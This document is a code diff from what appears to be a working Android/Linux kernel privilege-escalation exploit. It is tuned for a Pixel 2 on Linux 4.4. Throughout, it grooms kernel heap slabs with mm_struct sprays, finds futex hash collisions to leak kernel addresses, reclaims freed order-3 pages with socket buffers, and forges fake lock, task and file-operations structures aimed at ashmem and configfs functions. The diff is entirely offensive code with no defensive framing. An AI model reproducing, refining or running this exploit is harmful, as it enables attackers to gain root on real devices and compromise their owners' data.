-            g_heap.pair_base = payload_base + kPairBaseOff;
+            g_heap.pair_base = payload_base + pl.pair_base;
             g_heap.next_pair = 1; /* pair 0 is used for the initial mmap write */
-            g_heap.fake_lock = payload_base + kPairBaseOff;
+            g_heap.fake_lock = payload_base + pl.pair_base;
             g_heap.fake_w0 = g_heap.fake_lock + 0x40;
-            g_heap.fake_task = payload_base + FAKE_TASK_OFF;
+            g_heap.fake_task = payload_base + pl.fake_task;
             *value_out = vma1;
             return true;
         }
 
-        fill_lock_waiter(skb, LOCK_OFF, W0_OFF, payload_base);
-        const uintptr_t fake_lock = payload_base + LOCK_OFF;
-        const uintptr_t fake_w0 = payload_base + W0_OFF;
-        const uintptr_t fake_task = payload_base + FAKE_TASK_OFF;
-        const uintptr_t fake_fops = payload_base + FOPS_OFF;
+        fill_lock_waiter(skb, pl.lock, pl.w0, payload_base);
+        const uintptr_t fake_lock = payload_base + pl.lock;
+        const uintptr_t fake_w0 = payload_base + pl.w0;
+        const uintptr_t fake_task = payload_base + pl.fake_task;
+        const uintptr_t fake_fops = payload_base + pl.fops;
         const uintptr_t value = value_from_fops ? fake_fops : fixed_value;
 
         if (value_from_fops) {
@@ -723,15 +1133,15 @@ namespace {
                 return static_cast<uint64_t>(image_base) + off;
             };
             const kernel::FileOpsGeometry &fo = abi.fops;
-            put64(skb, FOPS_OFF + 0x00, 0);
-            put64(skb, FOPS_OFF + 0x08, text(*layout.noop_llseek_off));
-            put64(skb, FOPS_OFF + 0x10, text(*layout.configfs_read_off));
-            put64(skb, FOPS_OFF + 0x18, text(*layout.configfs_write_off));
-            put64(skb, FOPS_OFF + fo.ioctl_off, text(*layout.ashmem_ioctl_off));
-            put64(skb, FOPS_OFF + fo.compat_ioctl_off, text(*layout.ashmem_compat_ioctl_off));
-            put64(skb, FOPS_OFF + fo.mmap_off, text(*layout.ashmem_mmap_off));
-            put64(skb, FOPS_OFF + fo.open_off, text(*layout.ashmem_open_off));
-            put64(skb, FOPS_OFF + fo.release_off, text(*layout.ashmem_release_off));
+            put64(skb, pl.fops + 0x00, 0);
+            put64(skb, pl.fops + 0x08, text(*layout.noop_llseek_off));
+            put64(skb, pl.fops + 0x10, text(*layout.configfs_read_off));
+            put64(skb, pl.fops + 0x18, text(*layout.configfs_write_off));
+            put64(skb, pl.fops + fo.ioctl_off, text(*layout.ashmem_ioctl_off));
+            put64(skb, pl.fops + fo.compat_ioctl_off, text(*layout.ashmem_compat_ioctl_off));
+            put64(skb, pl.fops + fo.mmap_off, text(*layout.ashmem_mmap_off));
+            put64(skb, pl.fops + fo.open_off, text(*layout.ashmem_open_off));
+            put64(skb, pl.fops + fo.release_off, text(*layout.ashmem_release_off));
         }
 
         g_heap.payload_base = payload_base;
@@ -777,10 +1187,16 @@ namespace {
 
         const auto &abi = current_abi();
         const size_t reclaim_message_bytes = abi.reclaim_message_bytes;
+        const size_t reclaim_msgs_target = kReclaimMsgsTarget;
+        const bool user_page_capture = abi.is_linux_4_4;
+        const size_t capture_bytes = (mode == PageMode::Leak)
+                ? kPixel2KASLRPostBytes : kPixel2PostCaptureBytes;
+        const size_t post_prefill =
+                user_page_capture ? 0 : kReclaimPrefillMsgsTarget;
         const size_t mm_objs_per_slab = kOrder3Size / abi.mm_struct_stride;
-        const size_t prepare_count = 8 * mm_objs_per_slab;
+        const size_t prepare_count = (user_page_capture ? 16 : 8) * mm_objs_per_slab;
         const size_t spray_count = kSpraySlabs * mm_objs_per_slab;
-        const size_t pre_count = mm_objs_per_slab - 1;
+        const size_t pre_count = 2 * mm_objs_per_slab;
         const size_t post_count = mm_objs_per_slab;
         g_heap.prepare_children.assign(prepare_count, 0);
         g_heap.prepare_memfds.assign(prepare_count, -1);
@@ -794,6 +1210,7 @@ namespace {
         auto skb_buffer = std::make_unique<unsigned char[]>(SKB_SEND_SIZE);
         memset(skb_buffer.get(), 0x41, SKB_SEND_SIZE);
 
+        (void) seed_normal_high_order_pages();
         allocate_pinned_memfds(prepare_count, g_heap.prepare_memfds);
         allocate_pinned_memfds(spray_count, g_heap.spray_memfds);
 
@@ -809,6 +1226,7 @@ namespace {
         g_ks_for_child = ks;
         pr_info("[select-spray] mm spray + kernelsnitch ready (cpu=%d table=%zu collisions=%zu) +%lldms\n",
                 cpu_count, ks->futex_hash_table_size, ks->collisions, elapsed_ms());
+
 
         int32_t start_gate[2] = {-1, -1};
         int32_t exit_gate[2] = {-1, -1};
@@ -841,7 +1259,20 @@ namespace {
          * slab's order-3 buddy can be freed later during the long collision
          * wait, letting the target slab coalesce into a higher buddy order so
          * the post-free order-3 reclaim burst misses it. */
-        const int32_t pin_sender = make_pool_socketpair();
+        int32_t pin_pair[2] = {-1, -1};
+        if (socketpair(AF_UNIX, SOCK_STREAM, 0, pin_pair) != 0) {
+            pin_pair[0] = pin_pair[1] = -1;
+        } else {
+            int32_t sndbuf = 4 << 20;
+            (void) setsockopt(pin_pair[0], SOL_SOCKET, SO_SNDBUF,
+                              &sndbuf, sizeof(sndbuf));
+            for (int32_t i = 0; i < 2; i++) {
+                const int32_t fl = fcntl(pin_pair[i], F_GETFL, 0);
+                if (fl >= 0) (void) fcntl(pin_pair[i], F_SETFL, fl | O_NONBLOCK);
+                g_heap.pool_fds.push_back(pin_pair[i]);
+            }
+        }
+        const int32_t pin_sender = pin_pair[0];
         auto pin_order3_buddy = [&]() {
             if (pin_sender < 0) return;
             struct iovec pin_iov {};
@@ -861,7 +1292,43 @@ namespace {
             g_heap.pre_children[i] = clone_worker_child();
             pin_order3_buddy();
         }
+        /* Allocate order-3 pages right after the target slab is created so
+         * its free order-3 buddy (if any) is pinned and the target stays on
+         * the order-3 list instead of coalescing into a higher-order block. */
+        if (user_page_capture) {
+            kernel::pin_to_core(static_cast<size_t>(main_cpu()));
+            create_reclaim_pool();
+        }
+        struct iovec pre_iov {};
+        pre_iov.iov_base = skb_buffer.get();
+        pre_iov.iov_len = reclaim_message_bytes;
+        struct msghdr pre_msg {};
+        pre_msg.msg_iov = &pre_iov;
+        pre_msg.msg_iovlen = 1;
+        auto drain_unmovable_order3 = [&](size_t count) {
+            size_t sent_total = 0;
+            std::vector<unsigned char> active(g_heap.reclaim_senders.size(), 1);
+            bool progress = true;
+            while (sent_total < count && progress) {
+                progress = false;
+                for (size_t i = 0; i < g_heap.reclaim_senders.size() &&
+                                   sent_total < count; i++) {
+                    if (!active[i]) continue;
+                    const ssize_t sent = sendmsg(g_heap.reclaim_senders[i],
+                                                 &pre_msg, MSG_DONTWAIT);
+                    if (sent == static_cast<ssize_t>(reclaim_message_bytes)) {
+                        sent_total++;
+                        progress = true;
+                    } else {
+                        active[i] = 0;
+                    }
+                }
+            }
+            pr_info("[select-spray] order3 buddy drain=%zu/%zu\n",
+                    sent_total, count);
+        };
         const pid_t leak_child = clone_leak_child();
+        if (user_page_capture) drain_unmovable_order3(512);
         pin_order3_buddy();
         for (size_t i = 0; i < g_heap.post_children.size(); i++) {
             g_heap.post_children[i] = clone_worker_child();
@@ -873,11 +1340,21 @@ namespace {
         g_leak_gate_write = -1;
         close(start_gate[0]);
         close(exit_gate[0]);
+        g_heap.leak_child_pid = leak_child;
+        g_heap.leak_exit_fd = exit_gate[1];
         for (size_t i = 0; i < g_heap.pre_children.size(); i++) {
             g_heap.pre_memfds[i] = open_proc_mem(g_heap.pre_children[i]);
             (void) kill(g_heap.pre_children[i], SIGKILL);
         }
         g_heap.leak_memfd = open_proc_mem(leak_child);
+        {
+            char linkpath[64], target[128] = {0};
+            snprintf(linkpath, sizeof(linkpath), "/proc/self/fd/%d", g_heap.leak_memfd);
+            ssize_t rl = readlink(linkpath, target, sizeof(target) - 1);
+            pr_info("[select-spray] leak_memfd=%d pid=%d link=%s\n",
+                    g_heap.leak_memfd, leak_child,
+                    rl > 0 ? target : "(none)");
+        }
         for (size_t i = 0; i < g_heap.post_children.size(); i++) {
             g_heap.post_memfds[i] = open_proc_mem(g_heap.post_children[i]);
             (void) kill(g_heap.post_children[i], SIGKILL);
@@ -909,20 +1386,32 @@ namespace {
             const char release = 1;
             (void) write(start_gate[1], &release, 1);
             close(start_gate[1]);
-            (void) write(exit_gate[1], &release, 1);
-            close(exit_gate[1]);
+            /* Keep exit_gate[1] open: the leak child stays alive while we scan
+             * and prefill so its mm_struct slab page cannot be discarded yet. */
         }
 
 
         pr_info("[select-spray] finding futex collisions... +%lldms\n", elapsed_ms());
-        int32_t leak_status = 0;
-        pid_t wp = 0;
         long long last_beat = 0;
         constexpr uint64_t kCollisionTimeoutMs = 120000;
+        bool collision_done = false;
         for (;;) {
-            wp = waitpid(leak_child, &leak_status, WNOHANG);
-            if (wp == leak_child) break;
-            if (wp < 0) {
+            if (ks->state == lsprivilege::kernelsnitch::KERNELSNITCH_COLLISIONS_FOUND ||
+                ks->state == lsprivilege::kernelsnitch::KERNELSNITCH_COLLISIONS_NOT_FOUND) {
+                if (ks->state == lsprivilege::kernelsnitch::KERNELSNITCH_COLLISIONS_NOT_FOUND ||
+                    __atomic_load_n(&ks->child_ready, __ATOMIC_ACQUIRE)) {
+                    collision_done = true;
+                    break;
+                }
+            }
+            int32_t status = 0;
+            const pid_t wp = waitpid(leak_child, &status, WNOHANG);
+            if (wp == leak_child) {
+                pr_warning("leak child exited early status=%d\n", status);
+                g_heap.leak_child_pid = -1;
+                break;
+            }
+            if (wp < 0 && errno != EINTR) {
                 pr_warning("waitpid leak child errno=%d\n", errno);
                 break;
             }
@@ -930,21 +1419,16 @@ namespace {
             if (static_cast<uint64_t>(waited) >= kCollisionTimeoutMs) {
                 pr_warning("leak child stuck >%llums, killing it\n",
                            static_cast<unsigned long long>(kCollisionTimeoutMs));
-                kill_and_reap(leak_child);
-                wp = leak_child;
-                leak_status = -1;
                 break;
             }
             if (waited - last_beat >= 2000) {
                 last_beat = waited;
                 pr_info("[select-spray]   collisions %llds\n", waited / 1000);
             }
-            usleep(50000);
+            usleep(10000);
         }
-        if (wp == leak_child && WIFEXITED(leak_status) && WEXITSTATUS(leak_status) != 0) {
-            pr_warning("leak child exit status=%d\n", leak_status);
-        }
-        if (!lsprivilege::kernelsnitch::context_has_collisions(ks)) {
+        if (!collision_done ||
+            !lsprivilege::kernelsnitch::context_has_collisions(ks)) {
             pr_warning("[select-spray] futex collisions not found\n");
             lsprivilege::kernelsnitch::context_destroy(ks);
             g_ks_for_child = nullptr;
@@ -982,13 +1466,31 @@ namespace {
         if (mm_out) *mm_out = leaked;
 
         const uintptr_t base = leaked & ~(kOrder3Size - 1);
-        if (!build_payload(skb_buffer.get(), base,
+        const bool use_ctl_page = abi.is_linux_4_4;
+        const uintptr_t payload_base = use_ctl_page
+                ? base : base - static_cast<uintptr_t>(abi.skb_data_delta);
+        if (!build_payload(skb_buffer.get(), payload_base,
                            session::g_exploit_session.profile.sigreturn_layout(),
                            image_base, mode, fixed_value, value_from_fops,
                            value_out, abi)) {
             pr_warning("[select-spray] payload build rejected\n");
             cleanup_heap_state(true);
             return 0;
+        }
+
+        if (use_ctl_page) {
+            /* The first 16 payload bytes are unused by the compact fake
+             * objects, so they double as a valid non-SOL_SOCKET cmsghdr for
+             * the control-buffer allocation path. */
+            put64(skb_buffer.get(), 0, kPixel2CtlCmsgLen);
+            put32(skb_buffer.get(), 8, 0xdead);
+            put32(skb_buffer.get(), 12, 0);
+            if (!arm_ctl_page_sender(skb_buffer.get(), kPixel2CtlBytes)) {
+                pr_warning("[select-spray] ctl sender arm failed errno=%d\n",
+                           errno);
+                cleanup_heap_state(true);
+                return 0;
+            }
         }
 
         int32_t raw_sv[2] = {-1, -1};
@@ -1039,7 +1541,7 @@ namespace {
          * target slab. */
         close(shaping[0]);
         close(shaping[1]);
-        create_reclaim_pool();
+        if (g_heap.reclaim_senders.empty()) create_reclaim_pool();
         kernel::pin_to_core(static_cast<size_t>(main_cpu()));
         for (int32_t i = 0; i < 4; i++) sched_yield();
 
@@ -1070,62 +1572,158 @@ namespace {
             return count;
         };
 
+        /* Pre-create the per-CPU switching threads before the target slab is
+         * released so their kernel allocations cannot disturb the order-3
+         * lists during the capture window. */
+        start_ping_hold_workers();
         /* Drain existing high-order blocks while the target slab is still
          * pinned by leak_memfd. */
-        const size_t prefilled = send_reclaim_burst(kReclaimPrefillMsgsTarget);
-        if (prefilled < kReclaimPrefillMsgsTarget) {
+        const size_t prefilled = send_reclaim_burst(post_prefill);
+        if (prefilled < post_prefill) {
             pr_warning("[select-spray] reclaim prefill=%zu/%zu\n",
-                       prefilled, kReclaimPrefillMsgsTarget);
+                       prefilled, post_prefill);
         }
         /* The prefill consumed the warmed kmalloc-4k head objects.  Warm the
          * head cache again while the target is still pinned so the first
          * post-free send cannot allocate a new kmalloc-4k slab (and steal the
          * freshly freed target page) before its order-3 frag is allocated. */
-        const size_t warmed_heads = warm_skb_header_caches(skb_buffer.get());
-        if (warmed_heads < kReclaimMsgsTarget * 2) {
-            pr_warning("[select-spray] post-prefill warmed heads=%zu/%zu\n",
-                       warmed_heads, kReclaimMsgsTarget * 2);
+        if (!user_page_capture) {
+            const size_t warmed_heads = warm_skb_header_caches(skb_buffer.get());
+            if (warmed_heads < reclaim_msgs_target * 2) {
+                pr_warning("[select-spray] post-prefill warmed heads=%zu/%zu\n",
+                           warmed_heads, reclaim_msgs_target * 2);
+            }
         }
-        release_lazy_active_mm_refs();
-        /* Keep the target slab full and pinned while the long prefill/warmup
-         * runs, then release it in one tight window.  Free the leak object
-         * first: that freezes the target slab on the per-CPU partial list.
-         * Freeing the remaining pre/post objects then leaves the frozen slab
-         * empty, and closing one object from each spray/prepare slab drives
-         * the CPU partial drain that discards the empty target slab to the
-         * buddy allocator immediately before the reclaim burst. */
-        if (g_heap.leak_memfd >= 0) {
-            close(g_heap.leak_memfd);
-            g_heap.leak_memfd = -1;
+        /* Collision discovery allocates and frees many task_struct/kernel
+         * slabs after the burst.  Drain Unmovable order-3/order-4 blocks once
+         * more while the target slab is still pinned so its order-3 and
+         * order-4 buddies are held by queued SKBs when it is released. */
+        if (user_page_capture) drain_unmovable_order3(512);
+        void *predrain_map = nullptr;
+        if (user_page_capture) {
+            predrain_map = predrain_movable_pages();
+            if (!prepare_capture_pages(capture_bytes)) {
+                if (predrain_map) munmap(predrain_map, kPixel2PredrainMaxBytes);
+                cleanup_heap_state(true);
+                return 0;
+            }
         }
-        for (size_t i = 0; i < g_heap.pre_memfds.size(); i++) {
+        /* The leak child's object sits at slot `slot` in the freshly allocated
+         * target slab.  Exactly the last `slot` pre children and the first
+         * `mm_objs_per_slab - 1 - slot` post children share that slab; free
+         * only those memfds so every other mm_struct slab stays allocated and
+         * cannot coalesce with the target's order-3 buddy. */
+        /* Free one object from 15 full spray slabs before touching the
+         * target.  The 15th freeze drains the previous 14 to the node partial
+         * list (>= min_partial), while the remaining spray and prepare slabs
+         * provide enough later freezes to force the now-empty target slab to
+         * be unfrozen and discarded to the buddy allocator. */
+        if (user_page_capture) {
+            for (size_t i = 0, done = 0;
+                 i < g_heap.spray_memfds.size() && done < 15;
+                 i += mm_objs_per_slab, done++) {
+                if (g_heap.spray_memfds[i] >= 0) {
+                    close(g_heap.spray_memfds[i]);
+                    g_heap.spray_memfds[i] = -1;
+                }
+            }
+        }
+        const size_t slot = static_cast<size_t>(
+                (leaked - base) / abi.mm_struct_stride);
+        const size_t pre_in_slab = std::min(slot, g_heap.pre_memfds.size());
+        const size_t post_in_slab = slot < mm_objs_per_slab
+                ? std::min(mm_objs_per_slab - 1 - slot,
+                           g_heap.post_memfds.size())
+                : 0;
+        pr_info("[select-spray] target slot=%zu pre_in_slab=%zu post_in_slab=%zu\n",
+                slot, pre_in_slab, post_in_slab);
+        for (size_t i = g_heap.pre_memfds.size() - pre_in_slab;
+             i < g_heap.pre_memfds.size(); i++) {
             if (g_heap.pre_memfds[i] >= 0) {
                 close(g_heap.pre_memfds[i]);
                 g_heap.pre_memfds[i] = -1;
             }
         }
-        for (size_t i = 0; i + 1 < g_heap.post_memfds.size(); i++) {
+        for (size_t i = 0; i < post_in_slab; i++) {
             if (g_heap.post_memfds[i] >= 0) {
                 close(g_heap.post_memfds[i]);
                 g_heap.post_memfds[i] = -1;
             }
         }
-        for (size_t i = 0; i < g_heap.spray_memfds.size(); i += mm_objs_per_slab) {
-            if (g_heap.spray_memfds[i] >= 0) {
-                close(g_heap.spray_memfds[i]);
-                g_heap.spray_memfds[i] = -1;
-            }
+        /* The leak child's object is the last live object in the target slab.
+         * Exit/reap it on this CPU so the slab becomes empty only now. */
+        if (g_heap.leak_exit_fd >= 0) {
+            const char release = 1;
+            (void) write(g_heap.leak_exit_fd, &release, 1);
+            close(g_heap.leak_exit_fd);
+            g_heap.leak_exit_fd = -1;
         }
-        for (size_t i = 0; i < g_heap.prepare_memfds.size(); i += mm_objs_per_slab) {
-            if (g_heap.prepare_memfds[i] >= 0) {
-                close(g_heap.prepare_memfds[i]);
-                g_heap.prepare_memfds[i] = -1;
-            }
+        if (g_heap.leak_child_pid > 0) {
+            pid_t w = 0;
+            do {
+                w = waitpid(g_heap.leak_child_pid, nullptr, 0);
+            } while (w < 0 && errno == EINTR);
+            g_heap.leak_child_pid = -1;
         }
-        const size_t reclaimed = send_reclaim_burst(kReclaimMsgsTarget);
-        if (reclaimed < kReclaimMsgsTarget) {
-            pr_warning("[select-spray] reclaim messages=%zu/%zu\n",
-                       reclaimed, kReclaimMsgsTarget);
+        /* Wake pre-created user threads on every allowed CPU so any kernel
+         * idle/worker that borrowed the leak child's mm as a lazy active_mm
+         * switches to a user mm and drops that last reference, without
+         * allocating or freeing order-3 task slabs at this critical moment. */
+        trigger_ping_hold_workers();
+        if (g_heap.leak_memfd >= 0) {
+            pr_info("[select-spray] closing leak_memfd=%d fcntl=%d\n",
+                    g_heap.leak_memfd, fcntl(g_heap.leak_memfd, F_GETFD));
+            errno = 0;
+            int cr = close(g_heap.leak_memfd);
+            pr_info("[select-spray] close leak_memfd ret=%d errno=%d\n", cr, errno);
+            g_heap.leak_memfd = -1;
+        }
+        if (use_ctl_page) {
+            /* Free one object from each full spray/prepare slab.  These slabs
+             * stay partial, but their frees fill the per-CPU partial list and
+             * force unfreeze_partials() to discard the now-empty target slab
+             * from the CPU partial list to the buddy allocator. */
+            for (size_t i = 0; i < g_heap.spray_memfds.size(); i += mm_objs_per_slab) {
+                if (g_heap.spray_memfds[i] >= 0) {
+                    close(g_heap.spray_memfds[i]);
+                    g_heap.spray_memfds[i] = -1;
+                }
+            }
+            for (size_t i = 0; i < g_heap.prepare_memfds.size(); i += mm_objs_per_slab) {
+                if (g_heap.prepare_memfds[i] >= 0) {
+                    close(g_heap.prepare_memfds[i]);
+                    g_heap.prepare_memfds[i] = -1;
+                }
+            }
+            if (!capture_payload_in_user_pages(skb_buffer.get(), capture_bytes)) {
+                pr_warning("[select-spray] user page payload capture failed\n");
+                if (predrain_map) munmap(predrain_map, kPixel2PredrainMaxBytes);
+                cleanup_heap_state(true);
+                return 0;
+            }
+            const bool ctl_blocked = release_ctl_page_sender();
+            if (!ctl_blocked) {
+                pr_warning("[select-spray] ctl order-3 page capture failed\n");
+            }
+            if (predrain_map) munmap(predrain_map, kPixel2PredrainMaxBytes);
+        } else {
+            for (size_t i = 0; i < g_heap.spray_memfds.size(); i += mm_objs_per_slab) {
+                if (g_heap.spray_memfds[i] >= 0) {
+                    close(g_heap.spray_memfds[i]);
+                    g_heap.spray_memfds[i] = -1;
+                }
+            }
+            for (size_t i = 0; i < g_heap.prepare_memfds.size(); i += mm_objs_per_slab) {
+                if (g_heap.prepare_memfds[i] >= 0) {
+                    close(g_heap.prepare_memfds[i]);
+                    g_heap.prepare_memfds[i] = -1;
+                }
+            }
+            const size_t reclaimed = send_reclaim_burst(reclaim_msgs_target);
+            if (reclaimed < reclaim_msgs_target) {
+                pr_warning("[select-spray] reclaim messages=%zu/%zu\n",
+                           reclaimed, reclaim_msgs_target);
+            }
         }
         /* The target page is now held by the reclaim SKBs.  Reap the parked
          * zombies; this releases their task_struct/sighand/signal slabs. */
@@ -1517,7 +2115,7 @@ out_ipc:
         }
         close(write_fd);
         close_parked_leak_child_fds();
-        /* Never exit: this mm now points at the fake VMA page. */
+        /* Fallback: never exit while mm->mmap may still reference the payload. */
         for (;;) pause();
     }
 
@@ -1583,6 +2181,10 @@ namespace lsprivilege::route {
         close(fds[0]);
         if (got != static_cast<ssize_t>(sizeof(ipc)) || !ipc.ok) {
             pr_warning("select leak child failed got=%zd ok=%d\n", got, ipc.ok);
+            (void) kill(child, SIGKILL);
+            int32_t st = 0;
+            while (waitpid(child, &st, 0) < 0 && errno == EINTR) {
+            }
             return false;
         }
         result->ok = true;
